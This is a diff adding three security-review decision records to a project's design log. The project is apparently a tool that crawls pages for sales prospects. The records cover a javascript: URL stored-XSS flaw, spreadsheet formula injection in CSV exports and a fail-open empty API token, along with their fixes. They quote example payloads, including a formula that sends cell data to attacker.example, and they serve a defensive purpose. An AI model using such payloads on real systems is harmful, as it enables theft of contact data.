@@ -474,3 +474,71 @@ confidence so anything read from the site outranks it.
 measuring prospect yield on companies that actually publish contactable
 buyers — which is the metric that matters (§10).
 
+---
+
+## D-023 — Untrusted URLs are validated at ingest and again at render
+**Date:** 2026-08-30 · **Status:** accepted (security review finding)
+
+**The vulnerability.** LinkedIn profile URLs were accepted from crawled pages
+on a substring test — `"linkedin.com/in/" in href`. A page the crawler visits
+could therefore supply
+`javascript:fetch('/api/export/prospects.csv')…//linkedin.com/in/jane`, which
+was stored and later rendered as an `href` in the operator UI. React does not
+block `javascript:` URLs; it warns in development and sets the attribute
+anyway.
+
+**Why it was serious.** D-014 keeps the operator token server-side, which
+defeats token theft — but the dev-server proxy attaches that token to every
+`/api` request from the UI origin. A script executing on that origin is
+therefore *fully authenticated without ever seeing the token*, and one click on
+a poisoned provenance link would have exfiltrated the entire contact database.
+The design that protects the token also amplifies any script that runs beside
+it.
+
+**Decision.** Two independent checks. At ingest, the URL is canonicalised
+(which rejects every non-HTTP scheme) and its registrable domain compared
+properly rather than by substring. At render, `safeHref`/`safeMailto`/`safeTel`
+return `undefined` for anything not matching an http(s) literal prefix, and
+every data-derived `href` goes through them.
+
+**Reasoning.** Ingest validation alone would leave rows already in the database
+dangerous, and future extractors would each have to remember. A guard at the
+point where a value becomes a navigation cannot be forgotten by a new caller.
+
+---
+
+## D-024 — Exported cells are neutralised against spreadsheet formulas
+**Date:** 2026-08-30 · **Status:** accepted (security review finding)
+
+**Context.** Every string in the CSV export — name, title, company, industry,
+address — was parsed off a page an attacker can author. `csv.writer` quotes but
+does not neutralise, so `=WEBSERVICE("https://attacker.example/?"&B2)` in a job
+title executes when the operator opens the file.
+
+**Decision.** Any cell beginning `=`, `+`, `-`, `@`, tab or carriage return is
+prefixed with an apostrophe.
+
+**Reasoning.** The payload executes in the operator's desktop spreadsheet, not
+in this application, so no amount of server-side hardening reaches it — the
+export itself is the boundary. The apostrophe is hidden by Excel and
+LibreOffice, so the value still reads correctly to a human.
+
+---
+
+## D-025 — An empty API token is misconfiguration, never consent
+**Date:** 2026-08-30 · **Status:** accepted (security review finding)
+
+**The vulnerability.** `require_token` returned successfully when `API_TOKEN`
+was empty and `APP_ENV` was anything other than `production` — and
+`development` is the default. A half-finished token rotation would have left
+the entire PII database, the CSV export and the control endpoints served to any
+unauthenticated caller, with one log line as the only signal.
+
+**Decision.** Startup and the request path both fail closed in every
+environment. Unauthenticated access requires `ALLOW_UNAUTHENTICATED=true`,
+which is explicit, documented and greppable.
+
+**Reasoning.** "Development" is a label, not a property of the data. A local
+instance holding real contact data is a real breach, and the safe branch should
+never be the one that requires remembering to opt in.
+
